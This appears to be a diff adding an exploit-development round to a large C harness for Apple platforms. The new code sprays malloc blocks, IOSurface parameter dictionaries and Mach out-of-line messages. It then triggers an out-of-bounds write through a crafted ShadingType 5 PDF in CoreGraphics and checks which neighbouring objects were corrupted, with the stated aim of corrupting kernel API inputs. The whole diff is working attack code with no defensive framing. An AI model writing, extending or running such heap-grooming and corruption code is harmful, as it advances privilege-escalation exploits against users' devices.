@@ -33210,6 +33210,308 @@ static void r562_kptr_provenance(void) {
 }
 
 /* ============================================================
+ * Round 563: Heap Geometry Probe + IOSurface Kernel-Side Overflow
+ *
+ * Phase 1: Determine CGShading buffer allocation size by spraying
+ *          different-sized objects and checking which get corrupted
+ * Phase 2: Attempt to corrupt IOSurfaceCreate input parameters
+ *          to cause kernel-side buffer mismatch
+ * Phase 3: Mach message OOL descriptor corruption attempt
+ * ============================================================ */
+
+static void r563_heap_geometry(void) {
+    rlog("=== Round 563: Heap Geometry + Kernel-Side Overflow ===\n");
+    rlog("Goal: Map OOB overflow geometry, then corrupt kernel API inputs\n\n");
+
+    /* ---- Phase 1: Heap spray with sentinel patterns, trigger OOB ---- */
+    rlog("--- Phase 1: CGShading buffer size determination ---\n");
+    rlog("Strategy: Spray different-sized malloc blocks, trigger OOB,\n");
+    rlog("check which got corrupted to find the allocation size class\n\n");
+
+    /* Spray sizes to test: 4KB, 8KB, 16KB, 32KB, 64KB */
+    int test_sizes[] = {4096, 8192, 16384, 32768, 65536};
+    int ntest = 5;
+    #define SPRAY_COUNT 64
+
+    for (int t = 0; t < ntest; t++) {
+        int sz = test_sizes[t];
+        uint8_t *blocks[SPRAY_COUNT];
+        int allocated = 0;
+
+        /* Spray blocks of this size */
+        for (int i = 0; i < SPRAY_COUNT; i++) {
+            blocks[i] = (uint8_t *)malloc(sz);
+            if (blocks[i]) {
+                /* Fill with unique sentinel: 0xAA + block index */
+                memset(blocks[i], 0xAA, sz);
+                *(uint32_t *)blocks[i] = 0xBEEF0000 | i;
+                *(uint32_t *)(blocks[i] + 4) = sz;
+                *(uint32_t *)(blocks[i] + sz - 8) = 0xDEAD0000 | i;
+                *(uint32_t *)(blocks[i] + sz - 4) = 0xCAFEBABE;
+                allocated++;
+            }
+        }
+
+        /* Free alternating blocks to create holes */
+        for (int i = 0; i < SPRAY_COUNT; i += 2) {
+            free(blocks[i]);
+            blocks[i] = NULL;
+        }
+
+        /* Trigger ShadingType 5 OOB — the CGShading buffer should fill a hole */
+        CFDataRef pdf = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+        CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf);
+        CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+        if (doc) {
+            CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+            if (page) {
+                CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+                uint32_t *pixels = (uint32_t *)calloc(64 * 64, 4);
+                CGContextRef ctx = CGBitmapContextCreate(pixels, 64, 64, 8, 64*4, cs,
+                    (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+                CGContextDrawPDFPage(ctx, page);
+                CGContextRelease(ctx);
+                CGColorSpaceRelease(cs);
+                free(pixels);
+            }
+            CGPDFDocumentRelease(doc);
+        }
+        CGDataProviderRelease(dp);
+        CFRelease(pdf);
+
+        /* Check remaining blocks for corruption */
+        int corrupted = 0;
+        for (int i = 1; i < SPRAY_COUNT; i += 2) {
+            if (!blocks[i]) continue;
+            uint32_t head = *(uint32_t *)blocks[i];
+            uint32_t head_sz = *(uint32_t *)(blocks[i] + 4);
+            uint32_t tail = *(uint32_t *)(blocks[i] + sz - 8);
+            uint32_t tail_m = *(uint32_t *)(blocks[i] + sz - 4);
+
+            if (head != (0xBEEF0000U | (unsigned)i) ||
+                head_sz != (uint32_t)sz ||
+                tail != (0xDEAD0000U | (unsigned)i) ||
+                tail_m != 0xCAFEBABEU) {
+                corrupted++;
+                if (corrupted <= 5) {
+                    rlog("  CORRUPTED block[%d] (size=%d):\n", i, sz);
+                    rlog("    head: 0x%08x (expected 0x%08x)\n", head, 0xBEEF0000 | i);
+                    rlog("    tail: 0x%08x (expected 0x%08x)\n", tail, 0xDEAD0000 | i);
+                    /* Dump first 64 bytes of corrupted block */
+                    rlog("    first 64 bytes:");
+                    for (int b = 0; b < 64; b++) {
+                        if (b % 16 == 0) rlog("\n      ");
+                        rlog("%02x ", blocks[i][b]);
+                    }
+                    rlog("\n");
+                }
+            }
+        }
+
+        rlog("  Size %d: %d/%d blocks corrupted\n", sz, corrupted, allocated/2);
+
+        /* Cleanup */
+        for (int i = 0; i < SPRAY_COUNT; i++) {
+            if (blocks[i]) free(blocks[i]);
+        }
+    }
+
+    /* ---- Phase 2: Corrupt IOSurfaceCreate dictionary ---- */
+    rlog("\n--- Phase 2: IOSurface dictionary corruption attempt ---\n");
+    rlog("Strategy: Place CFDictionary for IOSurfaceCreate adjacent to\n");
+    rlog("CGShading buffer, corrupt it via OOB, then call IOSurfaceCreate\n\n");
+
+    /* Create many CFMutableDictionaries with IOSurface params */
+    #define DICT_SPRAY_COUNT 128
+    CFMutableDictionaryRef dicts[DICT_SPRAY_COUNT];
+    int w = 64, h = 64, bpe = 4, bpr = 256;
+
+    for (int i = 0; i < DICT_SPRAY_COUNT; i++) {
+        dicts[i] = CFDictionaryCreateMutable(kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFDictionarySetValue(dicts[i], CFSTR("IOSurfaceWidth"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &w));
+        CFDictionarySetValue(dicts[i], CFSTR("IOSurfaceHeight"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &h));
+        CFDictionarySetValue(dicts[i], CFSTR("IOSurfaceBytesPerElement"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpe));
+        CFDictionarySetValue(dicts[i], CFSTR("IOSurfaceBytesPerRow"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpr));
+    }
+
+    /* Release half to create holes */
+    for (int i = 0; i < DICT_SPRAY_COUNT; i += 2) {
+        CFRelease(dicts[i]);
+        dicts[i] = NULL;
+    }
+
+    /* Trigger OOB */
+    CFDataRef pdf2 = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+    CGDataProviderRef dp2 = CGDataProviderCreateWithCFData(pdf2);
+    CGPDFDocumentRef doc2 = CGPDFDocumentCreateWithProvider(dp2);
+    if (doc2) {
+        CGPDFPageRef page2 = CGPDFDocumentGetPage(doc2, 1);
+        if (page2) {
+            CGColorSpaceRef cs2 = CGColorSpaceCreateDeviceRGB();
+            uint32_t *px2 = (uint32_t *)calloc(64 * 64, 4);
+            CGContextRef ctx2 = CGBitmapContextCreate(px2, 64, 64, 8, 64*4, cs2,
+                (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+            CGContextDrawPDFPage(ctx2, page2);
+            CGContextRelease(ctx2);
+            CGColorSpaceRelease(cs2);
+            free(px2);
+        }
+        CGPDFDocumentRelease(doc2);
+    }
+    CGDataProviderRelease(dp2);
+    CFRelease(pdf2);
+
+    /* Try to create IOSurfaces from surviving dicts */
+    int created = 0, failed = 0, abnormal = 0;
+    for (int i = 1; i < DICT_SPRAY_COUNT; i += 2) {
+        if (!dicts[i]) continue;
+
+        /* Read back the dict values to check for corruption */
+        CFNumberRef wn = (CFNumberRef)CFDictionaryGetValue(dicts[i], CFSTR("IOSurfaceWidth"));
+        CFNumberRef hn = (CFNumberRef)CFDictionaryGetValue(dicts[i], CFSTR("IOSurfaceHeight"));
+        int rw = 0, rh = 0;
+        if (wn) CFNumberGetValue(wn, kCFNumberIntType, &rw);
+        if (hn) CFNumberGetValue(hn, kCFNumberIntType, &rh);
+
+        if (rw != 64 || rh != 64) {
+            abnormal++;
+            rlog("  Dict[%d]: Width=%d Height=%d (CORRUPTED! expected 64x64)\n", i, rw, rh);
+
+            /* Try to create surface with corrupted params */
+            IOSurfaceRef s = IOSurfaceCreate(dicts[i]);
+            if (s) {
+                size_t asize = IOSurfaceGetAllocSize(s);
+                void *base = IOSurfaceGetBaseAddress(s);
+                rlog("    >>> SURFACE CREATED with corrupted params! size=%zu base=%p <<<\n",
+                     asize, base);
+                CFRelease(s);
+            } else {
+                rlog("    Surface creation rejected corrupted params\n");
+            }
+        } else {
+            IOSurfaceRef s = IOSurfaceCreate(dicts[i]);
+            if (s) { created++; CFRelease(s); }
+            else failed++;
+        }
+        CFRelease(dicts[i]);
+        dicts[i] = NULL;
+    }
+
+    rlog("  Normal surfaces created: %d, failed: %d, corrupted dicts: %d\n\n",
+         created, failed, abnormal);
+
+    /* ---- Phase 3: Mach OOL descriptor corruption ---- */
+    rlog("--- Phase 3: Mach OOL descriptor corruption ---\n");
+    rlog("Strategy: Place OOL descriptors adjacent to CGShading buffer,\n");
+    rlog("corrupt size field, receive inflated data\n\n");
+
+    /* Create receiving port */
+    mach_port_t recv_port;
+    mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &recv_port);
+    mach_port_insert_right(mach_task_self(), recv_port, recv_port, MACH_MSG_TYPE_MAKE_SEND);
+    struct mach_port_limits limits = { .mpl_qlimit = MACH_PORT_QLIMIT_MAX };
+    mach_port_set_attributes(mach_task_self(), recv_port,
+        MACH_PORT_LIMITS_INFO, (mach_port_info_t)&limits, MACH_PORT_LIMITS_INFO_COUNT);
+
+    /* Spray OOL data messages — each has a 4096-byte OOL region */
+    #define OOL_MSG_COUNT 32
+    uint8_t ool_data[4096];
+    memset(ool_data, 0xBB, sizeof(ool_data));
+    *(uint32_t *)ool_data = 0xFEEDFACE;
+
+    int ool_sent = 0;
+    for (int i = 0; i < OOL_MSG_COUNT; i++) {
+        struct {
+            mach_msg_header_t hdr;
+            mach_msg_body_t body;
+            mach_msg_ool_descriptor_t ool;
+        } msg;
+        memset(&msg, 0, sizeof(msg));
+        msg.hdr.msgh_bits = MACH_MSGH_BITS_COMPLEX | MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+        msg.hdr.msgh_size = sizeof(msg);
+        msg.hdr.msgh_remote_port = recv_port;
+        msg.hdr.msgh_local_port = MACH_PORT_NULL;
+        msg.hdr.msgh_id = 0x563 + i;
+        msg.body.msgh_descriptor_count = 1;
+        msg.ool.type = MACH_MSG_OOL_DESCRIPTOR;
+        msg.ool.address = ool_data;
+        msg.ool.size = sizeof(ool_data);
+        msg.ool.deallocate = 0;
+        msg.ool.copy = MACH_MSG_PHYSICAL_COPY;
+
+        kern_return_t kr = mach_msg(&msg.hdr, MACH_SEND_MSG | MACH_SEND_TIMEOUT,
+            sizeof(msg), 0, MACH_PORT_NULL, 100, MACH_PORT_NULL);
+        if (kr == KERN_SUCCESS) ool_sent++;
+    }
+    rlog("  Sent %d OOL messages (4096 bytes each)\n", ool_sent);
+
+    /* Trigger OOB */
+    CFDataRef pdf3 = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+    CGDataProviderRef dp3 = CGDataProviderCreateWithCFData(pdf3);
+    CGPDFDocumentRef doc3 = CGPDFDocumentCreateWithProvider(dp3);
+    if (doc3) {
+        CGPDFPageRef page3 = CGPDFDocumentGetPage(doc3, 1);
+        if (page3) {
+            CGColorSpaceRef cs3 = CGColorSpaceCreateDeviceRGB();
+            uint32_t *px3 = (uint32_t *)calloc(64 * 64, 4);
+            CGContextRef ctx3 = CGBitmapContextCreate(px3, 64, 64, 8, 64*4, cs3,
+                (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+            CGContextDrawPDFPage(ctx3, page3);
+            CGContextRelease(ctx3);
+            CGColorSpaceRelease(cs3);
+            free(px3);
+        }
+        CGPDFDocumentRelease(doc3);
+    }
+    CGDataProviderRelease(dp3);
+    CFRelease(pdf3);
+
+    /* Receive messages and check if OOL data was corrupted */
+    int corrupted_ool = 0;
+    for (int i = 0; i < ool_sent; i++) {
+        struct {
+            mach_msg_header_t hdr;
+            mach_msg_body_t body;
+            mach_msg_ool_descriptor_t ool;
+            mach_msg_trailer_t trailer;
+        } rmsg;
+        memset(&rmsg, 0, sizeof(rmsg));
+
+        kern_return_t kr = mach_msg(&rmsg.hdr,
+            MACH_RCV_MSG | MACH_RCV_TIMEOUT,
+            0, sizeof(rmsg), recv_port, 100, MACH_PORT_NULL);
+
+        if (kr == KERN_SUCCESS && rmsg.ool.address && rmsg.ool.size > 0) {
+            uint8_t *data = (uint8_t *)rmsg.ool.address;
+            uint32_t head = *(uint32_t *)data;
+            if (head != 0xFEEDFACE) {
+                corrupted_ool++;
+                rlog("  OOL msg[%d] CORRUPTED: head=0x%08x size=%u\n",
+                     i, head, rmsg.ool.size);
+                rlog("    first 32 bytes:");
+                for (int b = 0; b < 32 && b < (int)rmsg.ool.size; b++)
+                    rlog(" %02x", data[b]);
+                rlog("\n");
+            }
+            mach_vm_deallocate(mach_task_self(),
+                (mach_vm_address_t)rmsg.ool.address, rmsg.ool.size);
+        }
+    }
+    rlog("  Corrupted OOL messages: %d/%d\n", corrupted_ool, ool_sent);
+
+    /* Cleanup */
+    mach_port_deallocate(mach_task_self(), recv_port);
+    mach_port_mod_refs(mach_task_self(), recv_port, MACH_PORT_RIGHT_RECEIVE, -1);
+
+    rlog("\n=== Round 563 complete ===\n");
+}
+
+/* ============================================================
  * Round 517: SPTM race sanity check
  * (asuka4scape Phase 2 port)
  *
@@ -113258,6 +113560,12 @@ new_modes:
             rlog("*** rounds=554: AGX direct command submission probe ***\n\n");
             fflush(stdout);
             r554_agx_direct_submit();
+            goto done;
+        }
+        if (rounds == 563) {
+            rlog("*** rounds=563: Heap geometry probe ***\n\n");
+            fflush(stdout);
+            r563_heap_geometry();
             goto done;
         }
         if (rounds == 562) {
